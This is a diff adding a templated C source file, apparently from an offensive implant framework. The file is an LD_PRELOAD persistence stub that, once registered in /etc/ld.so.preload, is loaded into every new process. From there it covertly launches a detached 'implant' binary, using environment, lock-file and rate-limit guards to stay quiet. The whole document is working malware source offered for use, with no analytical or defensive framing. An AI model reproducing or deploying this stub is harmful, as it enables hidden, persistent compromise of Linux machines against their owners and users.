@@ -1,0 +1,76 @@
+/* LD_PRELOAD stub for Linux persistence.
+ *
+ * /etc/ld.so.preload makes the dynamic loader map this file into every new
+ * process. The constructor starts the implant once and then gets out of the
+ * way: the child is detached, the parent continues its normal work.
+ *
+ * Guards:
+ *   - GRVK_RUN in the environment stops a re-entry from the implant itself.
+ *   - an exclusive lock in /dev/shm stops two processes starting at the same
+ *     moment from both forking.
+ *   - a stamp file rate-limits a start to once per RATE_LIMIT seconds, so a
+ *     busy machine does not spawn a storm of implants.
+ */
+#define _GNU_SOURCE
+#include <fcntl.h>
+#include <signal.h>
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <sys/file.h>
+#include <sys/stat.h>
+#include <sys/types.h>
+#include <time.h>
+#include <unistd.h>
+
+#define IMPLANT_PATH "{{ implant_path }}"
+#define LOCK_PATH    "/dev/shm/{{ lock_name }}.lock"
+#define STAMP_PATH   "/dev/shm/{{ lock_name }}.stamp"
+#define RATE_LIMIT   90
+
+static int stamp_is_fresh(void) {
+    struct stat st;
+    if (stat(STAMP_PATH, &st) != 0) return 0;
+    return (time(NULL) - st.st_mtime) < RATE_LIMIT;
+}
+
+static void touch_stamp(void) {
+    int fd = open(STAMP_PATH, O_CREAT | O_WRONLY | O_TRUNC, 0600);
+    if (fd >= 0) close(fd);
+}
+
+static void start_implant(void) {
+    if (getenv("GRVK_RUN")) return;
+    if (stamp_is_fresh()) return;
+
+    int lock = open(LOCK_PATH, O_CREAT | O_RDWR, 0600);
+    if (lock < 0) return;
+    if (flock(lock, LOCK_EX | LOCK_NB) != 0) {   /* another process is starting it */
+        close(lock);
+        return;
+    }
+
+    setenv("GRVK_RUN", "1", 1);
+    touch_stamp();
+
+    pid_t p = fork();
+    if (p == 0) {
+        if (fork() != 0) _exit(0);               /* detach from the caller */
+        setsid();
+        int devnull = open("/dev/null", O_RDWR);
+        if (devnull >= 0) {
+            dup2(devnull, STDIN_FILENO);
+            dup2(devnull, STDOUT_FILENO);
+            dup2(devnull, STDERR_FILENO);
+            if (devnull > 2) close(devnull);
+        }
+        execl(IMPLANT_PATH, IMPLANT_PATH, (char *)NULL);
+        _exit(0);
+    }
+
+    close(lock);                                  /* releases the lock */
+}
+
+__attribute__((constructor)) static void grvk_ctor(void) {
+    start_implant();
+}
